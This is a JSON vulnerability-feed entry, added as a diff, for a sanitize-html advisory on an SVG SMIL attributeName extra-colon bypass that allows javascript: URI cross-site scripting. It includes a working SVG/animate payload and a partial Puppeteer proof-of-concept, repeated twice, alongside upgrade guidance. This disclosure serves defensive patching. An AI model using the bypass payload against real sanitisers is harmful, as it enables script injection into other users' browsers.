@@ -1,0 +1,148 @@
+{
+  "id": "GHSA-8g6g-w2rq-xcmc",
+  "osv_id": "GHSA-8g6g-w2rq-xcmc",
+  "aliases": [
+    "CVE-2026-145156"
+  ],
+  "cves": [
+    "CVE-2026-145156"
+  ],
+  "feed_summary": "sanitize-html: SMIL attributeName extra-colon bypass (e.g. \"xlink:href:x\") allows javascript: URI injection (XSS); incomplete fix of GHSA-374f-7chj-9948",
+  "feed_details": "### Summary\n\nsanitize-html 2.18.0 and 2.18.1 (latest) still let a SMIL `<animate>` or `<set>` element animate a link's `xlink:href` to a `javascript:` URL when `attributeName` has an extra colon, for example `attributeName=\"xlink:href:x\"`. The 2.18.0 fix (GHSA-374f-7chj-9948) removes animate/set when `attributeName` is `href` or `xlink:href`, but the extra-colon spelling is kept together with `values=\"javascript:...\"`, and Chrome resolves it to `xlink:href`. Clicking the link then runs the script. This looks like an incomplete fix of GHSA-374f-7chj-9948.\n\n### Affected configurations\n\nDefault options are **not** affected (svg/animate are not allowed, and the payload is stripped). It affects configurations that allow SVG animation elements:\n\n- allow-all: `{ allowedTags: false, allowedAttributes: false, allowedSchemes: ['http', 'https'] }`\n- an allowlist on top of the defaults that adds `svg`, `animate` (or `set`), `a`, and allows the animate attributes `href`, `attributename`, `values`\n- the documented SVG case-preserving setup (`lowerCaseTags: false`, `lowerCaseAttributeNames: false`) with those tags allowed\n\nThese are the same kinds of configurations the 2.18.0 SMIL fix was meant to protect, since the `javascript:` scheme is already blocked by `allowedSchemes` there.\n\n### Details\n\nInput:\n\n```html\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a id=\"q\" href=\"https://safe.example/ok\"><rect width=\"200\" height=\"80\" fill=\"blue\"></rect><text x=\"10\" y=\"40\">click</text></a><animate href=\"#q\" attributeName=\"xlink:href:x\" values=\"javascript:alert(1)\" dur=\"0.01s\" fill=\"freeze\"></animate></svg>\n```\n\nResult with sanitize-html 2.18.1 and the allow-all config above: the output keeps `<animate href=\"#q\" attributename=\"xlink:href:x\" values=\"javascript:alert(1)\" ...>`. In Chrome 156.0.8078.47 the link's `href.animVal` becomes `javascript:alert(1)`, and a click raises the alert dialog. Same result with the allowlist config.\n\nControls, same run: `attributeName=\"href\"` and `attributeName=\"xlink:href\"` are removed by the 2.18.0 fix and the link keeps `https://safe.example/ok`, no dialog. Default options strip the payload entirely.\n\nNote: in an older Chrome (137) the sanitizer output is the same but Chrome did not apply the animation, so the browser-side effect depends on the Chrome version; current Chrome applies it.\n\n### Suggested fix (from reporter)\n\nWhen deciding whether an animate/set targets a URL attribute, normalise `attributeName` the way browsers do (take the local name after the first prefix separator, and treat any value whose local part starts with `href` as a URL attribute), or reject `attributeName` values containing more than one colon.\n\n### PoC\n\n`run.sh` (runs the PoC in the official Puppeteer image with bundled Chrome; `PPTR` selects the image tag):\n\n```sh\n#!/bin/sh\ndocker run --rm -v \"$PWD\":/w -w /w --user root -e PUPPETEER_CACHE_DIR=/home/pptruser/.cache/puppeteer -e NODE_PATH=/home/pptruser/node_modules \\\n  ghcr.io/puppeteer/puppeteer:${PPTR:-latest} sh -c 'rm -rf node_modules package*.json; npm i --silent --no-audit --no-fund --no-save sanitize-html@2.18.1 >/dev/null 2>&1 && node poc.js'\n```\n\n`poc.js`:\n\n```js\n// sanitize-html 2.18.x: SMIL attributeName \"xlink:href:x\" survives and Chrome animates xlink:href to javascript:\nconst sanitizeHtml = require('sanitize-html');\nconst puppeteer = require('puppeteer');\n\nconst payload = (attr) =>\n  '<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">' +\n  '<a id=\"q\" href=\"https://safe.example/ok\"><rect width=\"200\" height=\"80\" fill=\"blue\"></rect>' +\n  '<text x=\"10\" y=\"40\">click</text></a>' +\n  `<animate href=\"#q\" attributeName=\"${attr}\" values=\"javascript:alert(1)\" dur=\"0.01s\" fill=\"freeze\"></animate></svg>`;\n\nconst configs = {\n  'default options': undefined,\n  'allow-all, schemes http/https': { allowedTags: false, allowedAttributes: false, allowedSchemes: ['http', 'https'] },\n  'allowlist adding svg/animate': {\n    allowedT",
+  "published": "2026-12-22T19:47:59Z",
+  "modified": "2026-12-22T20:00:09.892515057Z",
+  "severity": "MODERATE",
+  "severity_source": "feed (GHSA-8g6g-w2rq-xcmc)",
+  "cvss": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N",
+  "kev": false,
+  "kev_date_added": null,
+  "affected": [
+    {
+      "ecosystem": "npm",
+      "package": "sanitize-html",
+      "layer": "build-and-tooling",
+      "introduced": [],
+      "fixed": [
+        "2.18.2"
+      ],
+      "last_affected": [],
+      "purl": "pkg:npm/sanitize-html"
+    }
+  ],
+  "versions": [
+    "2.18.2"
+  ],
+  "has_fix": true,
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/security/advisories/GHSA-8g6g-w2rq-xcmc"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-145156"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/pull/5733"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/commit/4585d192ffc428cb8a855d3da71cd8ae34f89e85"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/commit/bd727d101de798d574196173f3cbc4f9aaedb3f7"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/apostrophecms/apostrophe"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/blob/sanitize-html@2.18.2/packages/sanitize-html/CHANGELOG.md"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/apostrophecms/apostrophe/releases/tag/sanitize-html@2.18.2"
+    }
+  ],
+  "source": {
+    "name": "OSV.dev / GitHub Advisory Database",
+    "url": "https://osv.dev/vulnerability/GHSA-8g6g-w2rq-xcmc",
+    "license": "CC-BY-4.0"
+  },
+  "parts": {
+    "GHSA-8g6g-w2rq-xcmc": {
+      "osv_id": "GHSA-8g6g-w2rq-xcmc",
+      "aliases": [
+        "CVE-2026-145156"
+      ],
+      "summary": "sanitize-html: SMIL attributeName extra-colon bypass (e.g. \"xlink:href:x\") allows javascript: URI injection (XSS); incomplete fix of GHSA-374f-7chj-9948",
+      "details": "### Summary\n\nsanitize-html 2.18.0 and 2.18.1 (latest) still let a SMIL `<animate>` or `<set>` element animate a link's `xlink:href` to a `javascript:` URL when `attributeName` has an extra colon, for example `attributeName=\"xlink:href:x\"`. The 2.18.0 fix (GHSA-374f-7chj-9948) removes animate/set when `attributeName` is `href` or `xlink:href`, but the extra-colon spelling is kept together with `values=\"javascript:...\"`, and Chrome resolves it to `xlink:href`. Clicking the link then runs the script. This looks like an incomplete fix of GHSA-374f-7chj-9948.\n\n### Affected configurations\n\nDefault options are **not** affected (svg/animate are not allowed, and the payload is stripped). It affects configurations that allow SVG animation elements:\n\n- allow-all: `{ allowedTags: false, allowedAttributes: false, allowedSchemes: ['http', 'https'] }`\n- an allowlist on top of the defaults that adds `svg`, `animate` (or `set`), `a`, and allows the animate attributes `href`, `attributename`, `values`\n- the documented SVG case-preserving setup (`lowerCaseTags: false`, `lowerCaseAttributeNames: false`) with those tags allowed\n\nThese are the same kinds of configurations the 2.18.0 SMIL fix was meant to protect, since the `javascript:` scheme is already blocked by `allowedSchemes` there.\n\n### Details\n\nInput:\n\n```html\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a id=\"q\" href=\"https://safe.example/ok\"><rect width=\"200\" height=\"80\" fill=\"blue\"></rect><text x=\"10\" y=\"40\">click</text></a><animate href=\"#q\" attributeName=\"xlink:href:x\" values=\"javascript:alert(1)\" dur=\"0.01s\" fill=\"freeze\"></animate></svg>\n```\n\nResult with sanitize-html 2.18.1 and the allow-all config above: the output keeps `<animate href=\"#q\" attributename=\"xlink:href:x\" values=\"javascript:alert(1)\" ...>`. In Chrome 156.0.8078.47 the link's `href.animVal` becomes `javascript:alert(1)`, and a click raises the alert dialog. Same result with the allowlist config.\n\nControls, same run: `attributeName=\"href\"` and `attributeName=\"xlink:href\"` are removed by the 2.18.0 fix and the link keeps `https://safe.example/ok`, no dialog. Default options strip the payload entirely.\n\nNote: in an older Chrome (137) the sanitizer output is the same but Chrome did not apply the animation, so the browser-side effect depends on the Chrome version; current Chrome applies it.\n\n### Suggested fix (from reporter)\n\nWhen deciding whether an animate/set targets a URL attribute, normalise `attributeName` the way browsers do (take the local name after the first prefix separator, and treat any value whose local part starts with `href` as a URL attribute), or reject `attributeName` values containing more than one colon.\n\n### PoC\n\n`run.sh` (runs the PoC in the official Puppeteer image with bundled Chrome; `PPTR` selects the image tag):\n\n```sh\n#!/bin/sh\ndocker run --rm -v \"$PWD\":/w -w /w --user root -e PUPPETEER_CACHE_DIR=/home/pptruser/.cache/puppeteer -e NODE_PATH=/home/pptruser/node_modules \\\n  ghcr.io/puppeteer/puppeteer:${PPTR:-latest} sh -c 'rm -rf node_modules package*.json; npm i --silent --no-audit --no-fund --no-save sanitize-html@2.18.1 >/dev/null 2>&1 && node poc.js'\n```\n\n`poc.js`:\n\n```js\n// sanitize-html 2.18.x: SMIL attributeName \"xlink:href:x\" survives and Chrome animates xlink:href to javascript:\nconst sanitizeHtml = require('sanitize-html');\nconst puppeteer = require('puppeteer');\n\nconst payload = (attr) =>\n  '<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">' +\n  '<a id=\"q\" href=\"https://safe.example/ok\"><rect width=\"200\" height=\"80\" fill=\"blue\"></rect>' +\n  '<text x=\"10\" y=\"40\">click</text></a>' +\n  `<animate href=\"#q\" attributeName=\"${attr}\" values=\"javascript:alert(1)\" dur=\"0.01s\" fill=\"freeze\"></animate></svg>`;\n\nconst configs = {\n  'default options': undefined,\n  'allow-all, schemes http/https': { allowedTags: false, allowedAttributes: false, allowedSchemes: ['http', 'https'] },\n  'allowlist adding svg/animate': {\n    allowedT",
+      "published": "2026-12-22T19:47:59Z",
+      "modified": "2026-12-22T20:00:09.892515057Z",
+      "severity": "MODERATE",
+      "severity_source": "feed",
+      "cvss": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N",
+      "affected": [
+        {
+          "ecosystem": "npm",
+          "package": "sanitize-html",
+          "layer": "build-and-tooling",
+          "introduced": [],
+          "fixed": [
+            "2.18.2"
+          ],
+          "last_affected": [],
+          "purl": "pkg:npm/sanitize-html"
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/security/advisories/GHSA-8g6g-w2rq-xcmc"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-145156"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/pull/5733"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/commit/4585d192ffc428cb8a855d3da71cd8ae34f89e85"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/commit/bd727d101de798d574196173f3cbc4f9aaedb3f7"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/apostrophecms/apostrophe"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/blob/sanitize-html@2.18.2/packages/sanitize-html/CHANGELOG.md"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/apostrophecms/apostrophe/releases/tag/sanitize-html@2.18.2"
+        }
+      ]
+    }
+  },
+  "first_seen": "2026-12-23T01:30:24.999118+00:00",
+  "copy": {
+    "headline": "sanitize-html extra-colon bypass can run script from a clicked link",
+    "plain": "sanitize-html still lets an SVG animation change a link to a javascript address when the attribute name has an extra colon. An earlier fix only blocked the exact names, so this spelling slips through. Default settings are not affected. Apps that allow SVG animation tags can run attacker script when someone clicks the link.",
+    "who": "If you use sanitize-html with SVG animations allowed, or with all tags allowed. Default settings are not affected.",
+    "urgency": "this-week",
+    "source": "agent",
+    "written_at": "2026-12-23T01:50:22.583728+00:00",
+    "writer": "patchline-agent (Hermes)"
+  },
+  "fix_prompt": "In this project, upgrade the npm package sanitize-html to version 2.18.2 or later. Update package.json and the lockfile, reinstall dependencies, then run the full test suite and the build. Read sanitize-html's release notes between the current version and the target for breaking changes, and change only what the upgrade requires. Advisory: GHSA-8g6g-w2rq-xcmc."
+}
